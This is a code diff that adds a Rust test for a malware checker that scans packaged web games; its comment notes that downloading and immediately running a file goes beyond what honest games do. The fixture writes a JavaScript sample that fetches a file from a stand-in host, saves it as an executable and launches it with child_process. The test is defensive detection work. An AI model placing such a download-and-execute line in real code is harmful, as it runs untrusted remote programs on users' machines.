@@ -1085,6 +1085,22 @@ fn guard_reads_web_games() {
     assert!(r.scripts >= 4 && r.unread == 0 && was.iter().all(|(p, b)| fs::read(p).unwrap() == *b), "проверка только читает");
 }
 
+/// Скачать и сразу запустить: это уже не «бывает и у честных игр».
+#[test]
+fn guard_downloader_is_the_worst() {
+    let d = temp("ob_guard_");
+    for (n, b) in tyrano_files() {
+        put(&d, n, b);
+    }
+    put(&d, "Rain.exe", "MZ");
+    put(&d, "data/others/a.js", "fetch('https://site.example/a').then(b => fs.writeFileSync('a.exe', b));\nrequire('child_process').exec('a.exe')");
+    put(&d, "data/others/b.js", "require('child_process').exec('x')");
+    let r = guard::check(&detect(&d).unwrap());
+    let got: Vec<_> = r.marks.iter().map(|m| (m.level, m.kind, m.file.rsplit('/').next().unwrap())).collect();
+    assert_eq!(got, [(3, "run", "a.js"), (3, "load", "a.js"), (2, "run", "b.js"), (1, "net", "a.js")]);
+    assert!(r.marks.iter().all(|m| !m.near.is_empty()));
+}
+
 #[test]
 fn guard_looks_into_asar() {
     let d = temp("ob_guard_");
